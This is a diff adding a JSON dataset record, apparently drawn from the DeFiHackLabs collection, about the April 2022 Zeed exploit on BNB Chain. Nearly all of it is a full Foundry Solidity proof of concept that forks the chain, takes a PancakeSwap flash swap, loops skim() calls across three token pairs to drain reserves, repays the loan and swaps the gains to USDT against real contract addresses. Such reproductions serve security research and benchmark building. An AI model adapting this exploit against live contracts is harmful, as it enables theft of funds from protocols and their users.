@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20220401_zeed",
+  "slug": "zeed_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Zeed",
+  "attack_date": "2022-04-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Zeed - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity 0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ncontract ContractTest is Test {\n    IPancakeRouter pancakeRouter = IPancakeRouter(payable(0x6CD71A07E72C514f5d511651F6808c6395353968));\n    IPancakePair usdtYeedHoSwapPair = IPancakePair(0x33d5e574Bd1EBf3Ceb693319C2e276DaBE388399);\n    IPancakePair usdtYeedPair = IPancakePair(0xA7741d6b60A64b2AaE8b52186adeA77b1ca05054);\n    IPancakePair hoYeedPair = IPancakePair(0xbC70FA7aea50B5AD54Df1edD7Ed31601C350A91a);\n    IPancakePair zeedYeedPair = IPancakePair(0x8893610232C87f4a38DC9B5Ab67cbc331dC615d6);\n    IERC20 yeed = IERC20(0xe7748FCe1D1e2f2Fd2dDdB5074bD074745dDa8Ea);\n    IERC20 usdt = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 17_132_514); // fork bsc at block 17132514\n    }\n\n    function testExploit() public {\n        yeed.approve(address(pancakeRouter), type(uint256).max);\n        (uint112 _reserve0, uint112 _reserve1,) = usdtYeedHoSwapPair.getReserves();\n        usdtYeedHoSwapPair.swap(0, _reserve1 - 1, address(this), new bytes(1));\n        emit log_named_uint(\"Before exploit, USDT balance of attacker:\", usdt.balanceOf(msg.sender));\n        address[] memory path = new address[](3);\n        path[0] = address(yeed);\n        path[1] = hoYeedPair.token0();\n        path[2] = usdtYeedPair.token0();\n        pancakeRouter.swapExactTokensForTokens(\n            yeed.balanceOf(address(this)), 0, path, msg.sender, block.timestamp + 120\n        );\n        emit log_named_uint(\"After exploit, USDT balance of attacker:\", usdt.balanceOf(msg.sender));\n    }\n\n    function pancakeCall(address sender, uint256 amount0, uint256 amount1, bytes calldata data) public {\n        yeed.transfer(address(usdtYeedPair), amount1);\n        for (uint256 i = 0; i < 10; i++) {\n            usdtYeedPair.skim(address(hoYeedPair));\n            hoYeedPair.skim(address(zeedYeedPair));\n            zeedYeedPair.skim(address(usdtYeedPair));\n        }\n\n        usdtYeedPair.skim(address(this));\n        hoYeedPair.skim(address(this));\n        zeedYeedPair.skim(address(this));\n\n        yeed.transfer(msg.sender, (amount1 * 1000) / 997);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2022-04/Zeed_exp.sol",
+    "is_unlisted": true
+  }
+}
